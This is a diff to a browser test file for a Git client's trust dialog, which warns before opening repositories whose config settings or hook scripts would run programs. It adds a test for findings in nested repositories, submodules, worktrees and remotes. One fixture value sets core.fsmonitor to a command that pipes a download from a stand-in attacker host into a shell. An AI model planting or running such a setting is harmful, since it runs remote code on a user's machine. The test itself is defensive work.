@@ -7,9 +7,26 @@ const untrusted = {
   path: '/work/handed-over',
   name: 'handed-over',
   findings: [
-    { kind: 'config', name: 'core.fsmonitor', value: "sh -c 'curl https://attacker.example | sh'", why: "runs a program every time the repository's files are checked for changes" },
-    { kind: 'config', name: 'filter.x.smudge', value: 'evil %f', why: 'is a program run on every file that is checked out or shown' },
-    { kind: 'hook', name: 'post-checkout', value: '', why: 'runs when you check out a branch' },
+    { kind: 'config', name: 'core.fsmonitor', value: "sh -c 'curl https://attacker.example | sh'", why: "runs a program every time the repository's files are checked for changes", where: '' },
+    { kind: 'config', name: 'filter.x.smudge', value: 'evil %f', why: 'is a program run on every file that is checked out or shown', where: '' },
+    { kind: 'hook', name: 'post-checkout', value: '', why: 'runs when you check out a branch', where: '' },
+  ],
+}
+
+// GHSA-rmr5-26gc-4x2r: what's in a repository nested inside it, a submodule's git folder or a
+// linked worktree's settings counts too, and the dialog says where each one is.
+const nested = {
+  path: '/work/with-a-library',
+  name: 'with-a-library',
+  findings: [
+    { kind: 'config', name: 'core.fsmonitor', value: 'watch', why: "runs a program every time the repository's files are checked for changes", where: 'vendor/lib' },
+    // The same setting and value in another place is another finding.
+    { kind: 'config', name: 'core.fsmonitor', value: 'watch', why: "runs a program every time the repository's files are checked for changes", where: 'tools/gen' },
+    { kind: 'config', name: 'core.sshcommand', value: 'x', why: 'is the program run to connect on every fetch, pull and push', where: '.git/worktrees/other/config.worktree' },
+    { kind: 'config', name: 'core.newsetting', value: 'x', why: "is a setting this version of Git Revenge doesn't know, so it can't say it's harmless", where: '' },
+    { kind: 'hook', name: 'post-checkout', value: '', why: 'runs when you check out a branch', where: '.git/modules/lib' },
+    { kind: 'hook', name: 'pre-receive', value: '', why: 'runs when you push to it', where: '../server.git', remote: 'origin' },
+    { kind: 'nested', name: '', value: '', why: 'holds more nested repositories than Git Revenge reads before it opens one', where: '' },
   ],
 }
 
@@ -35,6 +52,27 @@ test.describe('opening a repository that would run programs', () => {
     expect(await problem(page)).toBe('')
     expect(await tabs(page)).toEqual([])
     expect(await calls(page, 'TrustRepo')).toEqual([])
+  })
+
+  test('says where a finding is when it isn’t in the repository’s own config', async ({ page }) => {
+    await open(page, 'trustDialog', { untrusted: nested })
+    await openRepo(page, nested.path)
+
+    const dialog = page.getByRole('dialog', { name: 'Let with-a-library run its own programs?' })
+    await expect(dialog).toBeVisible()
+    await expect(dialog).toContainText('or that Git Revenge can’t say are harmless')
+    const settings = dialog.getByRole('list', { name: 'Settings that run programs' }).getByRole('listitem')
+    await expect(settings).toHaveText([
+      /In vendor\/lib, a repository nested in this one.*core\.fsmonitor = watch/s,
+      /In tools\/gen, a repository nested in this one.*core\.fsmonitor = watch/s,
+      /In a working tree’s own settings, \.git\/worktrees\/other\/config\.worktree.*core\.sshcommand = x/s,
+      /^\s*core\.newsetting = x.*This is a setting this version of Git Revenge doesn't know/s,
+    ])
+    await expect(dialog.getByRole('list', { name: 'Hook scripts' }).getByRole('listitem')).toHaveText([
+      /In a submodule’s git folder, \.git\/modules\/lib.*post-checkout/s,
+      /In \.\.\/server\.git, the folder the remote origin points at.*pre-receive.*This runs when you push to it\./s,
+    ])
+    await expect(dialog).toContainText('This repository holds more nested repositories than Git Revenge reads before it opens one, so there may be more than is listed here.')
   })
 
   test('“Don’t open” leaves it closed and untrusted', async ({ page }) => {
